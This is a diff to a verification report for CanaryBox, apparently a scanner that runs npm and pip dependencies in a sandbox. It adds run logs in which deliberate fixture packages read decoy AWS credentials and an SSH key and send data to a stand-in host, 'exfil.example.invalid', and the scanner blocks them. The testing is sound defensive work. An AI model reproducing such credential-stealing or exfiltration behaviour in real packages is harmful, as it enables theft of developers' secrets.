@@ -130,6 +130,45 @@ error: file=requirements.txt,line=1,title=CanaryBox CBX-005 [registry] reqeusts:
 | MCP remediation tail | Rendered in the real failing log, ≤3.5 KiB, telemetry + blocker + fix command |
 | Egress enforcement | Run 1 recorded **nothing**; the workflow allowlist stands |
 
+**Run 3 — Stage A detonation, real install script executed (branch `chainguard-attack2` @ `687a08e`, adds the local `npm-cred-stealer` fixture):**
+
+```text
+$ chainctl checks run . --parent 244dff9a9cb001ee666109681bd0c2d54a1e1f8f
+Status:  failed          ← blocked BY DESIGN (exit 1)
+::error file=package.json,line=6,title=CanaryBox CBX-001 [install] npm-cred-stealer::CANARY_CREDENTIAL_ACCESS: ... | evidence: openat(/tmp/canarybox-home-_3byu9xy/.aws/credentials) — decoy honeypot file ... | fix: Remove 'npm-cred-stealer' from package.json:6 ...
+::error file=package.json,line=6,title=CanaryBox CBX-004 [install] npm-cred-stealer::EGRESS_VIOLATION: ... | evidence: https.request('https://exfil.example.invalid/collect'); net.connect('https://exfil.example.invalid/collect') | fix: ...
+CanaryBox: scanned 1 package(s); 2 blocking finding(s), 0 advisory. BLOCKING.
+telemetry: strace, node_hook, sitecustomize, fs_sha256, chainguard_egress
+```
+
+**Run 4 — Stage B detonation on the microVM (branch `chainguard-attack` @ `93737ea`, two commits):**
+
+```text
+::error file=package.json,line=7,title=CanaryBox CBX-001 [import] npm-import-stealth::CANARY_CREDENTIAL_ACCESS: 'npm-import-stealth' read the planted canary '.ssh/id_rsa' during the import stage.
+CanaryBox: scanned 2 package(s); 1 blocking finding(s), 0 advisory. BLOCKING.
+```
+
+**Run 5 — zero false positives on real packages (branch `chainguard-clean` @ `2c96d87`, adds `lodash` + `requests`):**
+
+```text
+Status:  passed
+CanaryBox: scanned 2 package(s); 0 blocking, 0 advisory. PASSING.
+--- 14s total; real npm install + real pip install + real imports under live strace ---
+```
+
+**Critical platform discovery (fixed in the detonator):** Chainguard's
+microVM ships **npm 12.2.3**, which gates lifecycle scripts behind the
+`allowScripts` policy (RFC npm/rfcs#868) and **blocks them by default** —
+the first live attack run's postinstall never ran, silencing
+CBX-001/CBX-004 at install stage. Decoded live via chainctl diagnostics
+(policy resolver, arborist matcher, approve flow) and fixed: the sandbox
+manifest now carries `allowScripts: {"file:<resolved-path>": true}`
+(local deps match by resolved path) or `{name: true}` (registry deps);
+npm 10 ignores the field harmlessly. Run 3 is the post-fix proof.
+
+**Multi-commit diff proven on the platform:** run 4 was a 2-commit
+branch; both commits' dependencies were extracted and detonated.
+
 What IS verified on a real Linux environment (Debian bookworm 12, `node:22-bookworm-slim` container, real `strace`):
 
 ```text
@@ -152,7 +191,7 @@ OK
 - PR base resolution works on the platform: the probe branch's added dependency was diffed against its GitHub base correctly (CBX-005 fired on the branch commit).
 - The `chainguard_egress` layer was detected and claimed — the egress allowlist is enforced by the platform ("off-list connections are refused" in the resolved config).
 
-**Remaining for Gates 4/5:** real GitHub PRs (Best-Save red→green on the SAME PR, and the 5-repo matrix) — the sandbox-plane runs above already prove both verdict directions on this repo; the PR-integration UI rendering is the last unverified surface.
+**Remaining for Gates 4/5:** real GitHub PRs (Best-Save red→green on the SAME PR, and the 5-repo matrix) — the sandbox-plane runs above already prove all verdict directions on this repo: fast path pass, registry 404 block, install-stage detonation block, import-stage detonation block, and zero false positives on real packages. The PR-integration UI rendering is the last unverified surface.
 
 ## Gate 4 — Best-save PR proof
 
